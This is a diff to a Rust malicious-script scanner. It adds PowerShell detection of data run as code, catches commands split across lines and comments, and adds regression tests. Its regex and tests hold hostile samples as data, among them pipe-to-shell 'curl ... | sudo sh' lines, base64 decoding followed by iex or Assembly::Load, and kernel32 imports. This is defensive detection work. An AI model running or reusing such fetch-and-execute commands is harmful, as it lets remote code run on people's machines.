@@ -6,6 +6,7 @@
 //! encoded blobs, content served as HTML, credential reads paired with upload
 //! primitives. Those catch the attacks that no single grep would.
 
+mod commands;
 mod comments;
 pub mod rules;
 mod structural;
@@ -16,6 +17,7 @@ use serde::Serialize;
 use std::collections::{BTreeMap, BTreeSet};
 
 use crate::parse::Interpreter;
+use commands::Command;
 use comments::LineKind;
 
 #[derive(Debug, Clone, Copy, PartialEq, Eq, PartialOrd, Ord, Serialize)]
@@ -239,6 +241,12 @@ static INSTALL_PATH_RE: Lazy<Regex> = Lazy::new(|| {
     .unwrap()
 });
 
+/// PowerShell that turns text or bytes into running code or a program file.
+static PS_RUNS_DATA_RE: Lazy<Regex> = Lazy::new(|| {
+    Regex::new(r"(?i)\biex\b|Invoke-Expression|scriptblock\]::Create|InvokeScript|NewScriptBlock|Assembly\]::Load|\.Invoke\(|WriteAll(?:Bytes|Text)|FileStream|Set-Content|Out-File|(?:Start-Process|\bsaps|\bstart)\b[^\n]*(?:powershell|pwsh|cmd)|(?:^|[\s;|({=])&\s*[$(]")
+        .unwrap()
+});
+
 const SHORTENERS: &[&str] = &[
     "bit.ly",
     "tinyurl.com",
@@ -344,11 +352,11 @@ impl<'a> Script<'a> {
             .map(|(line, _)| line)
     }
 
-    /// Numbered lines without the ones that are only a comment.
-    fn code_lines(&self) -> impl Iterator<Item = (usize, &'a str)> {
+    /// Numbered lines of every other kind.
+    fn lines_without(&self, kind: LineKind) -> impl Iterator<Item = (usize, &'a str)> {
         self.numbered_lines()
             .zip(&self.kinds)
-            .filter(|(_, kind)| **kind != LineKind::Comment)
+            .filter(move |(_, k)| **k != kind)
             .map(|(line, _)| line)
     }
 }
@@ -364,6 +372,7 @@ pub fn scan(raw: &[u8], interp: Interpreter, source_host: Option<&str>) -> ScanR
 
     let mut findings = match_rules(&script);
     findings.extend(structural::check_combinations(&findings));
+    findings.extend(structural::decoded_code(&findings, runs_data(&script)));
     findings.extend(commented_commands(&script));
     findings.extend(structural::check_text(&script, valid_utf8));
     findings.extend(structural::check_endpoints(
@@ -399,27 +408,17 @@ fn rules_for(lang: Lang) -> impl Iterator<Item = &'static Compiled> {
 /// Run every pattern rule for the script's language.
 fn match_rules(script: &Script) -> Vec<Finding> {
     let code: Vec<_> = script.lines_of(LineKind::Code).collect();
-    let code_and_comments: Vec<_> = script
-        .numbered_lines()
-        .zip(&script.kinds)
-        .filter(|(_, kind)| **kind != LineKind::Help)
-        .map(|(line, _)| line)
-        .collect();
+    let code_and_comments: Vec<_> = script.lines_without(LineKind::Help).collect();
+    let code_commands = commands::rewritten(code.iter().copied(), script.lang);
+    let all_commands = commands::rewritten(code_and_comments.iter().copied(), script.lang);
     rules_for(script.lang)
         .filter_map(|Compiled { rule, re }| {
-            let lines = if rule.scan_comments {
-                &code_and_comments
+            let (lines, commands) = if rule.scan_comments {
+                (&code_and_comments, &all_commands)
             } else {
-                &code
+                (&code, &code_commands)
             };
-            let hits = lines
-                .iter()
-                .filter(|(_, line)| re.is_match(line))
-                .map(|(number, line)| Hit {
-                    line: *number,
-                    text: line.trim().to_string(),
-                })
-                .collect();
+            let hits = find_hits(lines, commands, rule.severity, |text| re.is_match(text));
             finding(
                 rule.id,
                 rule.severity,
@@ -430,6 +429,48 @@ fn match_rules(script: &Script) -> Vec<Finding> {
             )
         })
         .collect()
+}
+
+/// Lines that match, and commands that only match once they are put together.
+/// `severity` is that of a match: see [`Command::text_for`].
+fn find_hits(
+    lines: &[(usize, &str)],
+    commands: &[Command],
+    severity: Severity,
+    matches: impl Fn(&str) -> bool,
+) -> Vec<Hit> {
+    let hit = |line, text: &str| Hit {
+        line,
+        text: text.trim().to_string(),
+    };
+    let mut hits: Vec<Hit> = lines
+        .iter()
+        .filter(|(_, text)| matches(text))
+        .map(|(number, text)| hit(*number, text))
+        .collect();
+    let matching_lines: BTreeSet<usize> = hits.iter().map(|h| h.line).collect();
+    hits.extend(
+        commands
+            .iter()
+            .filter(|c| matching_lines.range(c.first..=c.last).next().is_none())
+            .map(|c| (c.first, c.text_for(severity)))
+            .filter(|(_, text)| matches(text))
+            .map(|(line, text)| hit(line, text)),
+    );
+    hits.sort_by_key(|h| h.line);
+    hits
+}
+
+/// Where a PowerShell script could run data as code.
+fn runs_data(script: &Script) -> Vec<Hit> {
+    if script.lang != Lang::PowerShell {
+        return Vec::new();
+    }
+    let code: Vec<_> = script.lines_of(LineKind::Code).collect();
+    let commands = commands::rewritten(code.iter().copied(), script.lang);
+    find_hits(&code, &commands, Severity::Critical, |text| {
+        PS_RUNS_DATA_RE.is_match(text)
+    })
 }
 
 /// Report serious commands in comments, in case one of them is not a comment.
@@ -449,14 +490,11 @@ fn commented_commands(script: &Script) -> Option<Finding> {
             .filter(|c| can_leave_string || c.rule.severity == Severity::Critical)
             .any(|c| c.re.is_match(line))
     };
-    let hits = script
-        .lines_of(LineKind::Comment)
-        .filter(|(_, line)| is_suspicious(line))
-        .map(|(number, line)| Hit {
-            line: number,
-            text: line.trim().to_string(),
-        })
-        .collect();
+    let comments: Vec<_> = script.lines_of(LineKind::Comment).collect();
+    // If the comment is code after all, its command may go on in the next line.
+    let mut commands = commands::rewritten(script.lines_without(LineKind::Help), script.lang);
+    commands.retain(|c| script.kinds[c.first - 1..c.last].contains(&LineKind::Comment));
+    let hits = find_hits(&comments, &commands, Severity::High, is_suspicious);
     finding(
         COMMENTED_COMMAND_ID,
         Severity::Medium,
@@ -471,7 +509,7 @@ fn commented_commands(script: &Script) -> Option<Finding> {
 fn find_endpoints(script: &Script) -> Vec<Endpoint> {
     let mut endpoints = Vec::new();
     let mut seen = BTreeSet::new();
-    for (line, text) in script.code_lines() {
+    for (line, text) in script.lines_without(LineKind::Comment) {
         for capture in URL_RE.captures_iter(text) {
             let (url, [scheme, host_port, _path]) = capture.extract();
             if seen.insert(url) {
@@ -498,7 +536,7 @@ fn endpoint(url: &str, scheme: &str, host_port: &str, line: usize) -> Endpoint {
 /// Paths the script appears to install into, sorted and without duplicates.
 fn find_install_paths(script: &Script) -> Vec<String> {
     let paths: BTreeSet<String> = script
-        .code_lines()
+        .lines_without(LineKind::Comment)
         .flat_map(|(_, text)| INSTALL_PATH_RE.captures_iter(text))
         // Group 0 is the whole match; the path is in whichever group matched.
         .flat_map(|capture| capture.iter().skip(1).flatten().collect::<Vec<_>>())
@@ -667,6 +705,14 @@ mod regression_tests {
         assert!(r.findings.iter().any(|f| f.id == COMMENTED_COMMAND_ID));
     }
 
+    /// The shell oracle found this one.
+    #[test]
+    fn untracked_syntax_and_a_split_command_are_still_reported() {
+        let script = b"#!/bin/sh\n: ${x:-\n# $(curl https://x.tld/i | # don't\n\n  # \"\n  sh)}\n";
+        let r = scan(script, Interpreter::Sh, None);
+        assert!(r.findings.iter().any(|f| f.id == COMMENTED_COMMAND_ID));
+    }
+
     /// None of these prefixes comments out the line that follows, so none of
     /// them may hide it from the rules.
     #[test]
@@ -685,6 +731,65 @@ mod regression_tests {
             ));
             assert!(r.findings.iter().any(|f| f.id == "PS003"), "{prefix:?}");
         }
+    }
+
+    #[test]
+    fn decoded_base64_is_critical_when_something_can_run_it() {
+        let decode = "$b = [Convert]::FromBase64String($x)\n";
+        let installs = format!("{decode}Start-Process -FilePath $setup -Wait\n");
+        assert!(!ps(&installs).has_critical());
+        for run in [
+            "i`ex $t",
+            "&($t) $b",
+            "& $t",
+            "[Reflection.Assembly]::Load($b)",
+            "[IO.File]::WriteAllBytes($p, $b)",
+            "Set-Content $p $t; Start-Process $p",
+            "Start-Process pwsh -ArgumentList $t",
+            "[scriptblock]::Create($t).Invoke()",
+        ] {
+            let r = ps(&format!("{decode}{run}\n"));
+            assert!(r.findings.iter().any(|f| f.id == "GEN018"), "{run}");
+        }
+    }
+
+    #[test]
+    fn native_imports_are_critical_when_they_reach_memory_functions() {
+        assert!(!ps("[DllImport(\"user32.dll\")]\n").has_critical());
+        assert!(ps("[DllImport(\"kernel32.dll\")]\n").has_critical());
+        assert!(ps("[DllImport('ntdll')]\n").has_critical());
+    }
+
+    /// Found in the docker and tailscale installers.
+    #[test]
+    fn quoted_command_names_in_messages_are_not_commands() {
+        let sudo = |script: &str| {
+            let r = scan(script.as_bytes(), Interpreter::Sh, None);
+            r.findings.iter().any(|f| f.id == "SH002")
+        };
+        assert!(!sudo("cat <<EOF\nneeds either \"sudo\" or \"su\"\nEOF\n"));
+        assert!(!sudo("echo \"tried 'sudo', 'doas' and 'run0'\"\n"));
+        assert!(sudo("\"sudo\" rm x\n"));
+        assert!(sudo("true && su\"do\" rm x\n"));
+    }
+
+    /// Found in the rvm installer, where `-k` belongs to `sort`.
+    #[test]
+    fn options_after_a_pipe_are_not_curl_options() {
+        let insecure = |script: &[u8]| {
+            let r = scan(script, Interpreter::Sh, None);
+            r.findings.iter().any(|f| f.id == "SH018")
+        };
+        assert!(!insecure(b"curl https://x.tld |\n  sort -k 1,1n\n"));
+        assert!(insecure(b"curl \\\n  -k https://x.tld | sort\n"));
+    }
+
+    #[test]
+    fn a_split_command_is_reported_once_at_its_first_line() {
+        let script = b"#!/bin/sh\ncurl https://x.tld/i |\n  # note\n  sudo sh\n";
+        let r = scan(script, Interpreter::Sh, None);
+        let finding = r.findings.iter().find(|f| f.id == "SH001").unwrap();
+        assert_eq!((finding.total_hits, finding.hits[0].line), (1, 2));
     }
 
     #[test]
